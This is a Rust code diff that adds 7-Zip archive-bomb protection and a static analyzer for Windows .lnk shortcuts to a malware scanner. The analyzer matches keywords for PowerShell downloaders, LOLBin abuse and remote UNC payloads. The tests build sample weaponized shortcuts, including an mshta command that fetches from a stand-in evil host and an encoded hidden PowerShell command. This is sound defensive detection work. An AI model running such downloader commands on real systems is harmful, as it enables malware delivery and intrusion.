@@ -23,6 +23,12 @@ use crate::unpacker::{validate_entry_name, ArchiveLimits, ArchiveTraversalAction
 /// Legacy OLE2 Compound Binary File magic bytes (`.doc`, `.xls`, `.ppt`, `vbaProject.bin`).
 pub const OLE2_MAGIC: [u8; 8] = [0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1];
 
+/// 7-Zip archive magic header (`7z\xBC\xAF\x27\x1C`, `v1.7.0`).
+pub const SEVENZ_MAGIC: [u8; 6] = [0x37, 0x7A, 0xBC, 0xAF, 0x27, 0x1C];
+
+/// Windows Shell Link (`.lnk`, MS-SHLLINK) header size + CLSID prefix (`v1.7.0`).
+pub const LNK_MAGIC: [u8; 8] = [0x4C, 0x00, 0x00, 0x00, 0x01, 0x14, 0x02, 0x00];
+
 /// Standard ISO 9660 logical block size in bytes.
 const ISO_SECTOR_SIZE: usize = 2048;
 
@@ -65,6 +71,18 @@ pub fn is_tar_magic(bytes: &[u8]) -> bool {
 #[must_use]
 pub fn is_gzip_magic(bytes: &[u8]) -> bool {
     bytes.len() >= 10 && bytes[0] == 0x1F && bytes[1] == 0x8B && bytes[2] == 0x08
+}
+
+/// Returns `true` if `bytes` begins with the 7-Zip signature (`37 7A BC AF 27 1C`).
+#[must_use]
+pub fn is_7z_magic(bytes: &[u8]) -> bool {
+    bytes.len() >= SEVENZ_MAGIC.len() && bytes.starts_with(&SEVENZ_MAGIC)
+}
+
+/// Returns `true` if `bytes` begins with the Windows `.lnk` (MS-SHLLINK) header + CLSID.
+#[must_use]
+pub fn is_lnk_magic(bytes: &[u8]) -> bool {
+    bytes.len() >= 76 && bytes.starts_with(&LNK_MAGIC)
 }
 
 /// Static heuristic check for high-confidence malicious PDF actions (`/OpenAction` +
@@ -515,6 +533,360 @@ where
     Ok(())
 }
 
+/// Strictly bounded pure-memory 7-Zip (`.7z`) inspector with anti-7z-bomb
+/// entry-count, single-entry, cumulative-size, expansion-ratio, and path-traversal
+/// enforcement (`v1.7.0`). Zero disk writes.
+pub fn inspect_7z_bytes<F>(
+    bytes: &[u8],
+    container_label: &str,
+    limits: &ArchiveLimits,
+    mut on_member: F,
+) -> Result<(), S8Error>
+where
+    F: FnMut(&str, &[u8]) -> Result<ArchiveTraversalAction, S8Error>,
+{
+    if !is_7z_magic(bytes) {
+        return Ok(());
+    }
+
+    let compressed_len = (bytes.len() as u64).max(1);
+    let mut reader =
+        match sevenz_rust2::ArchiveReader::new(Cursor::new(bytes), sevenz_rust2::Password::empty())
+        {
+            Ok(r) => r,
+            Err(_) => return Ok(()),
+        };
+
+    let mut total_extracted: u64 = 0;
+    let mut entry_count: usize = 0;
+    let mut bomb_error: Option<S8Error> = None;
+    let mut stop_early = false;
+
+    let _ = reader.for_each_entries(|entry, data_reader| {
+        if stop_early || bomb_error.is_some() {
+            return Ok(false);
+        }
+        if entry.is_directory() {
+            return Ok(true);
+        }
+        entry_count = entry_count.saturating_add(1);
+        if entry_count > limits.max_entries {
+            bomb_error = Some(S8Error::ArchiveBombDetected {
+                reason: format!(
+                    "7z archive {container_label} exceeded max entry count ({})",
+                    limits.max_entries
+                ),
+            });
+            return Ok(false);
+        }
+
+        let raw_name = entry.name().to_string();
+        if let Err(err) = validate_entry_name(&raw_name, container_label) {
+            bomb_error = Some(err);
+            return Ok(false);
+        }
+
+        let declared = entry.size();
+        if declared > limits.max_single_entry_bytes {
+            return Ok(true);
+        }
+        if total_extracted.saturating_add(declared) > limits.max_total_extract_bytes {
+            bomb_error = Some(S8Error::ArchiveBombDetected {
+                reason: format!(
+                    "7z archive {container_label} exceeded total extraction limit ({} bytes)",
+                    limits.max_total_extract_bytes
+                ),
+            });
+            return Ok(false);
+        }
+
+        let mut buf = Vec::new();
+        let mut chunk = [0u8; 16 * 1024];
+        loop {
+            let n = match data_reader.read(&mut chunk) {
+                Ok(0) => break,
+                Ok(n) => n,
+                Err(_) => return Ok(true),
+            };
+            let next_entry_len = (buf.len() as u64).saturating_add(n as u64);
+            let next_total = total_extracted.saturating_add(next_entry_len);
+            if next_entry_len > limits.max_single_entry_bytes
+                || next_total > limits.max_total_extract_bytes
+            {
+                bomb_error = Some(S8Error::ArchiveBombDetected {
+                    reason: format!(
+                        "7z archive {container_label} exceeded extraction limit ({} bytes)",
+                        limits.max_total_extract_bytes
+                    ),
+                });
+                return Ok(false);
+            }
+            if next_total >= limits.ratio_check_min_bytes
+                && next_total / compressed_len > limits.max_expansion_ratio
+            {
+                bomb_error = Some(S8Error::ArchiveBombDetected {
+                    reason: format!(
+                        "7z archive {container_label} exceeded expansion ratio ({}x > {}x)",
+                        next_total / compressed_len,
+                        limits.max_expansion_ratio
+                    ),
+                });
+                return Ok(false);
+            }
+            if let Some(slice) = chunk.get(..n) {
+                buf.extend_from_slice(slice);
+            }
+        }
+
+        total_extracted = total_extracted.saturating_add(buf.len() as u64);
+        let breadcrumb = format!("{container_label}!{raw_name}");
+        match on_member(&breadcrumb, &buf) {
+            Ok(ArchiveTraversalAction::Stop) => {
+                stop_early = true;
+                Ok(false)
+            }
+            Ok(ArchiveTraversalAction::Continue) => Ok(true),
+            Err(err) => {
+                bomb_error = Some(err);
+                Ok(false)
+            }
+        }
+    });
+
+    if let Some(err) = bomb_error {
+        return Err(err);
+    }
+    Ok(())
+}
+
+/// Pure-Rust, zero-`unsafe` Windows `.lnk` (MS-SHLLINK) binary static analyzer (`v1.7.0`).
+///
+/// Extracts structured `StringData` (arguments, relative path, working dir) plus
+/// UTF-16LE/ASCII fallback strings from `.lnk` payloads and flags high-confidence
+/// weaponized shortcuts (encoded PowerShell, `mshta http`, `cmd /c` downloaders,
+/// or remote WebDAV UNC payload launchers) without executing anything.
+#[must_use]
+pub fn inspect_lnk_bytes(bytes: &[u8]) -> Option<ScanVerdict> {
+    if !is_lnk_magic(bytes) || bytes.len() > 2 * 1024 * 1024 {
+        return None;
+    }
+
+    let mut extracted = extract_lnk_strings(bytes);
+    if extracted.is_empty() {
+        return None;
+    }
+    extracted.make_ascii_lowercase();
+
+    // 1. PowerShell weaponized invocation inside shortcut arguments
+    let has_ps = extracted.contains("powershell") || extracted.contains("pwsh");
+    let has_ps_evil = extracted.contains("-enc")
+        || extracted.contains("-encodedcommand")
+        || extracted.contains("frombase64string")
+        || extracted.contains("downloadstring")
+        || extracted.contains("invoke-expression")
+        || extracted.contains(" iex ")
+        || extracted.contains("iex(")
+        || (extracted.contains("-w hidden") || extracted.contains("-windowstyle hidden"))
+            && (extracted.contains("http://")
+                || extracted.contains("https://")
+                || extracted.contains("bypass"));
+    if has_ps && has_ps_evil {
+        return Some(ScanVerdict::Malicious {
+            threat_name: "Lure.LNK.PowerShellLoader".to_string(),
+            severity: ThreatSeverity::High,
+            source: DetectionSource::Heuristic {
+                score: 94,
+                reasons: vec![
+                    "Windows .lnk shortcut invokes obfuscated/downloader PowerShell command"
+                        .to_string(),
+                ],
+            },
+        });
+    }
+
+    // 2. mshta / rundll32 / regsvr32 / certutil / bitsadmin LOLBin abuse
+    let has_mshta_remote = extracted.contains("mshta")
+        && (extracted.contains("http://")
+            || extracted.contains("https://")
+            || extracted.contains("javascript:")
+            || extracted.contains("vbscript:"));
+    let has_script_lolbin = (extracted.contains("regsvr32") && extracted.contains("/i:http"))
+        || (extracted.contains("certutil") && extracted.contains("-urlcache"))
+        || (extracted.contains("bitsadmin") && extracted.contains("/transfer"))
+        || (extracted.contains("rundll32")
+            && (extracted.contains("javascript:") || extracted.contains(r"\\")));
+    let has_cmd_dropper = extracted.contains("cmd.exe")
+        && (extracted.contains("/c") || extracted.contains("/k"))
+        && (extracted.contains("http://")
+            || extracted.contains("https://")
+            || extracted.contains("curl ")
+            || extracted.contains("powershell")
+            || extracted.contains("mshta")
+            || extracted.contains("certutil"));
+
+    if has_mshta_remote || has_script_lolbin || has_cmd_dropper {
+        return Some(ScanVerdict::Malicious {
+            threat_name: "Lure.LNK.LOLBinExecution".to_string(),
+            severity: ThreatSeverity::High,
+            source: DetectionSource::Heuristic {
+                score: 92,
+                reasons: vec![
+                    "Windows .lnk shortcut launches remote LOLBin payload (mshta/cmd/certutil/rundll32)"
+                        .to_string(),
+                ],
+            },
+        });
+    }
+
+    // 3. Remote WebDAV / SMB UNC executable target (`\\host\share\payload.exe|dll|vbs|hta|ps1`)
+    if contains_remote_unc_executable(&extracted) {
+        return Some(ScanVerdict::Suspicious {
+            threat_name: "Lure.LNK.RemoteUncPayload".to_string(),
+            score: 78,
+            reasons: vec![
+                "Windows .lnk shortcut points to an executable or script on a remote UNC/WebDAV share"
+                    .to_string(),
+            ],
+        });
+    }
+
+    None
+}
+
+fn extract_lnk_strings(bytes: &[u8]) -> String {
+    let mut combined = String::new();
+    let link_flags = read_u32_le(bytes, 20).unwrap_or(0);
+    let has_id_list = (link_flags & 0x0000_0001) != 0;
+    let has_link_info = (link_flags & 0x0000_0002) != 0;
+    let is_unicode = (link_flags & 0x0000_0080) != 0;
+
+    let mut pos: usize = 76; // sizeof(ShellLinkHeader)
+    if has_id_list {
+        if let Some(id_size) = read_u16_le(bytes, pos) {
+            pos = pos.saturating_add(2).saturating_add(usize::from(id_size));
+        }
+    }
+    if has_link_info {
+        if let Some(info_size) = read_u32_le(bytes, pos) {
+            let info_end = pos.saturating_add(info_size as usize).min(bytes.len());
+            if let Some(info_slice) = bytes.get(pos..info_end) {
+                append_printable_ascii(info_slice, &mut combined);
+            }
+            pos = info_end;
+        }
+    }
+
+    // Parse up to 5 structured StringData blocks: NAME, RELATIVE_PATH, WORKING_DIR, ARGS, ICON.
+    const STRING_FLAGS: [u32; 5] = [0x0004, 0x0008, 0x0010, 0x0020, 0x0040];
+    for flag in STRING_FLAGS {
+        if (link_flags & flag) == 0 {
+            continue;
+        }
+        let Some(char_count) = read_u16_le(bytes, pos) else {
+            break;
+        };
+        pos = pos.saturating_add(2);
+        let count = usize::from(char_count);
+        if is_unicode {
+            let byte_len = count.saturating_mul(2);
+            let Some(slice) = bytes.get(pos..pos.saturating_add(byte_len)) else {
+                break;
+            };
+            let utf16: Vec<u16> = slice
+                .as_chunks::<2>()
+                .0
+                .iter()
+                .map(|pair| u16::from_le_bytes(*pair))
+                .collect();
+            combined.push(' ');
+            combined.push_str(&String::from_utf16_lossy(&utf16));
+            pos = pos.saturating_add(byte_len);
+        } else {
+            let Some(slice) = bytes.get(pos..pos.saturating_add(count)) else {
+                break;
+            };
+            combined.push(' ');
+            combined.push_str(&String::from_utf8_lossy(slice));
+            pos = pos.saturating_add(count);
+        }
+    }
+
+    // Also inspect trailing ExtraData blocks (e.g. EnvironmentVariableDataBlock / DarwinDataBlock).
+    if let Some(tail) = bytes.get(pos..) {
+        append_printable_ascii(tail, &mut combined);
+        append_printable_utf16le(tail, &mut combined);
+    }
+
+    combined
+}
+
+fn append_printable_ascii(slice: &[u8], out: &mut String) {
+    let mut run = Vec::new();
+    for &b in slice {
+        if (0x20..=0x7E).contains(&b) {
+            run.push(b);
+        } else {
+            if run.len() >= 6 {
+                out.push(' ');
+                out.push_str(&String::from_utf8_lossy(&run));
+            }
+            run.clear();
+        }
+    }
+    if run.len() >= 6 {
+        out.push(' ');
+        out.push_str(&String::from_utf8_lossy(&run));
+    }
+}
+
+fn append_printable_utf16le(slice: &[u8], out: &mut String) {
+    let mut run = Vec::new();
+    for pair in slice.as_chunks::<2>().0 {
+        let ch = u16::from_le_bytes(*pair);
+        if (0x20..=0x7E).contains(&ch) {
+            run.push(ch as u8);
+        } else {
+            if run.len() >= 6 {
+                out.push(' ');
+                out.push_str(&String::from_utf8_lossy(&run));
+            }
+            run.clear();
+        }
+    }
+    if run.len() >= 6 {
+        out.push(' ');
+        out.push_str(&String::from_utf8_lossy(&run));
+    }
+}
+
+fn contains_remote_unc_executable(lower: &str) -> bool {
+    const RISKY_EXTS: &[&str] = &[
+        ".exe", ".dll", ".scr", ".vbs", ".vbe", ".js", ".jse", ".hta", ".ps1", ".bat", ".cmd",
+        ".msi",
+    ];
+    for token in lower.split_whitespace() {
+        let cleaned = token.trim_matches(|c| matches!(c, '"' | '\'' | '(' | ')' | ',' | ';'));
+        if let Some(rest) = cleaned.strip_prefix(r"\\") {
+            let mut parts = rest.split('\\');
+            let host = parts.next().unwrap_or_default();
+            if !host.is_empty()
+                && !host.eq_ignore_ascii_case("localhost")
+                && host != "127.0.0.1"
+                && !host.starts_with('?')
+                && RISKY_EXTS.iter().any(|ext| cleaned.ends_with(ext))
+            {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+fn read_u16_le(buf: &[u8], offset: usize) -> Option<u16> {
+    let slice = buf.get(offset..offset + 2)?;
+    Some(u16::from_le_bytes([slice[0], slice[1]]))
+}
+
 fn read_u32_le(buf: &[u8], offset: usize) -> Option<u32> {
     let slice = buf.get(offset..offset + 4)?;
     Some(u32::from_le_bytes([slice[0], slice[1], slice[2], slice[3]]))
@@ -707,6 +1079,95 @@ mod tests {
             Ok(ArchiveTraversalAction::Continue)
         })
         .expect_err("gzip bomb must be rejected");
+        assert!(matches!(err, S8Error::ArchiveBombDetected { .. }));
+    }
+
+    fn build_minimal_lnk(args: &str) -> Vec<u8> {
+        let mut buf = vec![0u8; 76];
+        buf[0..8].copy_from_slice(&LNK_MAGIC);
+        // LinkFlags: HasArguments (0x20) | IsUnicode (0x80)
+        buf[20..24].copy_from_slice(&0x0000_00A0u32.to_le_bytes());
+        let utf16: Vec<u16> = args.encode_utf16().collect();
+        buf.extend_from_slice(&(utf16.len() as u16).to_le_bytes());
+        for unit in utf16 {
+            buf.extend_from_slice(&unit.to_le_bytes());
+        }
+        buf
+    }
+
+    #[test]
+    fn lnk_analyzer_catches_weaponized_shortcuts_and_ignores_benign_ones() {
+        let benign = build_minimal_lnk(r"C:\Users\alice\Documents\notes.txt");
+        assert!(is_lnk_magic(&benign));
+        assert!(inspect_lnk_bytes(&benign).is_none());
+
+        let evil_ps = build_minimal_lnk("powershell.exe -w hidden -enc SQBFAFgA");
+        assert!(matches!(
+            inspect_lnk_bytes(&evil_ps),
+            Some(ScanVerdict::Malicious { .. })
+        ));
+
+        let evil_mshta = build_minimal_lnk("mshta.exe https://evil.example/invoice.hta");
+        assert!(matches!(
+            inspect_lnk_bytes(&evil_mshta),
+            Some(ScanVerdict::Malicious { .. })
+        ));
+
+        let unc_lure = build_minimal_lnk(r"\\198.51.100.42\share\invoice.exe");
+        assert!(matches!(
+            inspect_lnk_bytes(&unc_lure),
+            Some(ScanVerdict::Suspicious { .. })
+        ));
+    }
+
+    #[test]
+    fn sevenz_inspector_unpacks_members_and_blocks_7z_bomb() {
+        let mut sz_buf = Vec::new();
+        {
+            let mut writer =
+                sevenz_rust2::ArchiveWriter::new(Cursor::new(&mut sz_buf)).expect("7z writer");
+            let mut entry = sevenz_rust2::ArchiveEntry::new_file("lure/doc.vbs");
+            let payload = b"WScript.Echo \"7z test\"";
+            entry.size = payload.len() as u64;
+            writer
+                .push_archive_entry(entry, Some(Cursor::new(payload)))
+                .expect("push 7z entry");
+            writer.finish().expect("finish 7z");
+        }
+        assert!(is_7z_magic(&sz_buf));
+
+        let mut seen = Vec::new();
+        inspect_7z_bytes(
+            &sz_buf,
+            "invoice.7z",
+            &ArchiveLimits::default(),
+            |name, data| {
+                seen.push((name.to_string(), data.to_vec()));
+                Ok(ArchiveTraversalAction::Continue)
+            },
+        )
+        .expect("7z inspect");
+        assert_eq!(seen.len(), 1);
+        assert_eq!(seen[0].0, "invoice.7z!lure/doc.vbs");
+        assert_eq!(seen[0].1, b"WScript.Echo \"7z test\"");
+
+        // 12 MiB of zeroes compresses tightly inside 7z -> exceeds 10 MiB / 100:1 bomb ratio
+        let mut bomb_buf = Vec::new();
+        {
+            let mut writer =
+                sevenz_rust2::ArchiveWriter::new(Cursor::new(&mut bomb_buf)).expect("7z bomb");
+            let zeroes = vec![0u8; 12 * 1024 * 1024];
+            let mut entry = sevenz_rust2::ArchiveEntry::new_file("zero.bin");
+            entry.size = zeroes.len() as u64;
+            writer
+                .push_archive_entry(entry, Some(Cursor::new(zeroes)))
+                .expect("push bomb");
+            writer.finish().expect("finish bomb");
+        }
+        let err = inspect_7z_bytes(&bomb_buf, "bomb.7z", &ArchiveLimits::default(), |_, _| {
+            Ok(ArchiveTraversalAction::Continue)
+        })
+        .expect_err("7z bomb must be rejected");
         assert!(matches!(err, S8Error::ArchiveBombDetected { .. }));
     }
 }
